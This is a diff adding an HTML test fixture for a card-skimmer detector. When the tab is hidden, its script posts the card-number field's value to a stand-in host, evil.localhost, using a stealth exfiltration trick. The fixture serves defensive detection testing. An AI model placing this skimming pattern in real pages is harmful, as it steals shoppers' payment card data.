@@ -1,0 +1,35 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule F05 (T17). Technique: exfil only on
+     visibilitychange → hidden; the test makes the page hidden by focusing a
+     second tab. Blast radius: none. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T17 visibilitychange</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="go" type="button">Arm</button>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        document.getElementById("card").value = pan;
+        window.__cgSettled = { armed: true, started: Date.now() };
+      });
+      document.addEventListener("visibilitychange", () => {
+        if (document.visibilityState !== "hidden") {
+          return;
+        }
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        void fetch("http://evil.localhost:8080/t17", {
+          method: "POST",
+          mode: "no-cors",
+          body: pan,
+          headers: { "x-cardguard-channel": "t17" },
+        });
+        window.__cgSettled = { ...(window.__cgSettled ?? {}), fired: true, firedAt: Date.now() };
+      });
+    </script>
+  </body>
+</html>
